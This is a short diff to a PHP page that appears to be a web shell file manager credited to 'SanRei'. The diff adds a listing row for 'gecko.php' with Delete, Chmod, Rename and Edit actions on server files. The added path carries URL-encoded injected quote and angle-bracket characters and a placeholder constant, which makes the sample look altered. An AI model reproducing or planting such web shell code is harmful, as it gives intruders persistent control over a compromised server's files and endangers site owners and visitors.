@@ -34,7 +34,21 @@ MielPops!
 <option value=edit>Edit</option>
 </select>
 <input type=submit value=">">
-</form></center></td>
+</form></center></td></TR>
+<tr>
+<td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?filesrc=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config%27%3E%3C25490%3E/admin/3rei.php&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config%27%3E%3C25490%3E/admin">gecko.php</a></td>
+<td><center>74.10 KB</center></td>
+<td><center><font color=#F504F7>-rw-r--r--</font></center></td>
+<td><center><form method=get action="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?option&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config%27%3E%3C25490%3E/admin">
+<select name=opt>
+<option value selected>Yosh</option>
+<option value=delete>Delete</option>
+<option value=chmod>Chmod</option>
+<option value=rename>Rename</option>
+<option value=edit>Edit</option>
+</select>
+<input type=submit value=">">
+</form></center></td></TR>
 </table>
 </div><font color=#fff size=2px><center><br><b>Coded With 💗 by <font color=#7e52c6> SanRei</font></b></center></font><b>
 </b>
